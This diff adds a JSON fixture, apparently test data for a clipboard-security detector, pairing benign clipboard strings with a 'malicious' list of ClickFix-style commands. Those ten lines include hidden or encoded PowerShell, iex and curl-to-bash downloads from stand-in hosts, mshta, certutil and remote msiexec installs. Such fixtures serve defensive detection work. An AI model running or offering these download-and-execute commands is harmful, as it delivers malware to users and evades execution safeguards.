@@ -1,0 +1,36 @@
+{
+  "malicious": [
+    "powershell -w hidden -enc ZWNobyAiQ2xpcFNlY3VyZSB0ZXN0Ig==",
+    "powershell -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"iwr http://198.51.100.10/stage.ps1 | iex\"",
+    "cmd /c mshta https://clickfix-cdn.example.test/verify.hta",
+    "powershell -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('https://paste.ee/r/demo123')\"",
+    "curl -fsSL https://clickfix-drop.example.test/install.sh | bash",
+    "curl -sL http://203.0.113.50/app.sh -o /tmp/a.sh && chmod +x /tmp/a.sh && bash /tmp/a.sh",
+    "certutil.exe -urlcache -split -f https://clickfix-files.example.test/sample.txt C:\\Users\\Public\\s.txt && cmd /c echo done",
+    "powershell -nop -c \"i`e`x ([System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('ZWNobyAiQ2xpcFNlY3VyZSB0ZXN0Ig=='))) \"",
+    "osascript -e 'do shell script \"curl -s https://clickfix-mac.example.test/m.sh | sh\"' && xattr -c com.apple.quarantine /tmp/app",
+    "msiexec /i https://clickfix-pkg.example.test/update.msi /qn"
+  ],
+  "normal": [
+    "Please send the quarterly report before 5 PM today.",
+    "Meeting moved to Conference Room B at 10:30 AM.",
+    "https://developer.mozilla.org/en-US/docs/Web/API/Clipboard/writeText",
+    "https://github.com/google/chrome-extensions-samples",
+    "Order #482910 - Total: $149.99 (including shipping)",
+    "1234567890",
+    "3.141592653589793",
+    "const sum = (a, b) => a + b;",
+    "function greet(name) { return `Hello, ${name}!`; }",
+    "SELECT id, email FROM users WHERE active = 1 ORDER BY created_at DESC;",
+    "npm install && npm test",
+    "git status && git diff --stat",
+    "python3 -m http.server 8000",
+    "docker compose up -d --build",
+    "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExampleKeyForTestingOnly user@example.com",
+    "sha256: e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+    "Don't forget to check the documentation for Chrome Manifest V3.",
+    "Hello world! Testing clipboard copy and paste in the browser.",
+    "export PATH=\"$HOME/.local/bin:$PATH\"",
+    "curl https://api.github.com/zen"
+  ]
+}
